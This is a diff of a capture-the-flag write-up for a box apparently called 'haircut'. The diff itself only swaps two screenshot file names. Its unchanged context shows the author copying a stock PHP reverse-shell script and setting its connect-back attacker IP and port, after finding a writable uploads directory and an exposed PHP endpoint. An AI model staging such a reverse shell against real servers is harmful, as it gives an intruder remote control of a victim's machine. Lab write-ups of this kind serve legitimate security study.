@@ -49,7 +49,7 @@ Two interesting hits: a writable `uploads/` directory and an `exposed.php` endpo
 ## 2. Gaining a Foothold
 
 ### Staging a PHP reverse shell
-![](images/4.png)
+![](images/4.1.png)
 ```
 ┌──(iamwhoiam㉿stp369)-[~/haircut]
 └─$ cp /usr/share/webshells/php/php-reverse-shell.php .
@@ -59,7 +59,7 @@ Two interesting hits: a writable `uploads/` directory and an `exposed.php` endpo
 ```
 
 Edited the connect-back parameters:
-![](images/4.1.png)
+![](images/4.png)
 ```php
 $ip = '10.10.14.203';  // attacker IP
 $port = 369;
